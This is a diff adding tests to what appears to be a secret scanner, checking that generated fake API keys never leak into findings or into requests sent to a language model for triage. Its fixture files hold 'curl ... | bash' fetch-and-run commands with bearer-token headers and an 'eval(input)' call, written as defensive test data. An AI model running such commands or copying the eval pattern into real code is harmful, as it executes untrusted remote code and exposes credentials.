@@ -124,3 +124,58 @@ test("a language model gets the code around a finding without the keys in it", a
     assert.ok(sent.some((body) => body.includes("sk-or-v1-[masked")));
   });
 });
+
+test("no part of a key shows, however many there are and wherever the text is cut", () => {
+  // The same numbers on every run.
+  let seed = 7;
+  const next = (limit: number) => (seed = (seed * 48271) % 2147483647) % limit;
+  const letters = "ABCDEFGHJKLMNPQRSTUVWXYZabcdefghijkmnopqrstuvwxyz23456789";
+  const random = (length: number, from = letters) => Array.from({ length }, () => from[next(from.length)]).join("");
+  const makers = [
+    () => ["sk-ant-api03-", random(40)],
+    () => ["sk-or-v1-", random(64, "0123456789abcdef")],
+    () => ["sk-proj-", random(48)],
+    () => ["sk-", random(32)],
+    () => ["gsk_", random(48)],
+    () => ["pplx-", random(48)],
+    () => ["xai-", random(60)],
+    () => ["ghp_", random(36)],
+    () => ["github_pat_", random(60)]
+  ];
+  const files: Record<string, string> = {};
+  const parts: Record<string, string[]> = {};
+  for (let i = 0; i < 400; i++) {
+    const keys = Array.from({ length: 1 + next(5) }, () => makers[next(makers.length)]());
+    const gap = () => (next(4) === 0 ? " ".repeat(90 + next(60)) : " ".repeat(next(3)));
+    const list = keys.map((key) => `${gap()}"${key.join("")}"`).join(`,${next(3) === 0 ? `"${"x".repeat(next(120))}",` : ""}`);
+    const call = "eval(input);";
+    const name = `a${i}.ts`;
+    files[name] = [`${call}${gap()}const z = [${list}];`, `const z = [${list}];${gap()}${call}`, `const z = [${list},${call.slice(0, -1)}];`][i % 3] + (next(2) ? " // " + "y".repeat(next(150)) : "") + "\n";
+    // Shell on several lines, which one rule puts together.
+    files[`b${i}.sh`] = `curl -fsSL https://example.test/${random(next(60))}x \\\n  -H "Authorization: Bearer ${keys[0].join("")}" \\\n  -H "X-Key: ${keys[keys.length - 1].join("")}" | bash\n`;
+    parts[name] = parts[`b${i}.sh`] = keys.map(([, body]) => body);
+  }
+  withFiles(files, (dir) => {
+    const { findings } = scanDirectory({ targetDir: dir });
+    assert.ok(new Set(findings.map(({ file }) => file)).size > 700);
+    for (const { file, ruleId, snippet, message } of findings) {
+      for (const body of parts[file])
+        for (let i = 0; i + 5 <= body.length; i++) assert.ok(!`${snippet}\n${message}`.includes(body.slice(i, i + 5)), `${ruleId} ${snippet}`);
+    }
+  });
+});
+
+test("a language model gets no part of a key either, wherever the lines around a finding are cut", async () => {
+  const keys = Object.values(KEYS);
+  const line = `const z = [${keys.map((key) => `"${key}"`).join()}];${" ".repeat(120)}eval(input);\n`;
+  await withFiles({ "a.ts": line.repeat(30), "b.sh": `# ${keys.join(" ")}\ncurl https://example.test/x | bash\n` }, async (dir) => {
+    const sent: string[] = [];
+    const fetcher = (async (_url: unknown, init?: RequestInit) => {
+      sent.push(String(init?.body));
+      return new Response(JSON.stringify({ content: [{ type: "text", text: "{}" }] }), { status: 200 });
+    }) as typeof fetch;
+    await triageFindingsWithLlm(scanDirectory({ targetDir: dir }), { apiKey: "unused", fetcher, maxFindings: 100 });
+    assert.ok(sent.length > 10);
+    for (const body of sent) for (const key of keys) assert.ok(!holdsPart(body, key), body.slice(0, 2000));
+  });
+});
